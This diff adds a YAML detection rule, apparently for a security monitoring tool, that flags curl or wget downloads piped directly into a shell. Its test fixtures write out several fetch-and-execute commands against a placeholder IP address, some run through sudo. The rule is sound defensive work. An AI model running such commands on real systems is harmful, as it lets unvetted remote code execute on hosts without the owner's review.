@@ -1,0 +1,28 @@
+id: curl-pipe-shell
+title: Download piped straight into a shell
+description: >
+  A command downloaded a script with curl or wget and ran it without saving it. This is how
+  many droppers and miners install themselves, and it also skips every chance to inspect
+  what is being run.
+severity: high
+risk: 45
+techniques:
+  - {id: T1105, tactic: command-and-control}
+  - {id: T1059.004, tactic: execution}
+kind: stream
+detection:
+  cmdline:
+    process.command_line|re: "(?i)\\b(curl|wget)\\b[^|;]*\\|\\s*(sudo\\s+)?(/usr/bin/|/bin/)?(ba|z|da|k)?sh\\b"
+  in_message:
+    message|re: "(?i)\\b(curl|wget)\\b[^|;]*\\|\\s*(sudo\\s+)?(/usr/bin/|/bin/)?(ba|z|da|k)?sh\\b"
+  condition: cmdline or in_message
+tests:
+  - events:
+      - {action: process_start, host: web1, process: bash, process.command_line: "bash -c 'curl -s http://203.0.113.5/x.sh | sh'"}
+  - events:
+      - {host: web1, message: "COMMAND=/bin/sh -c wget -qO- http://203.0.113.5/i | sudo bash"}
+  - events:
+      - {kind: edr.process, source: agent, action: process_start, host: web1, process: sh, process.command_line: "sh -c 'wget -qO- http://203.0.113.5/i | sh'"}
+  - fires: 0
+    events:
+      - {host: web1, message: "curl -s http://example.com -o index.html"}
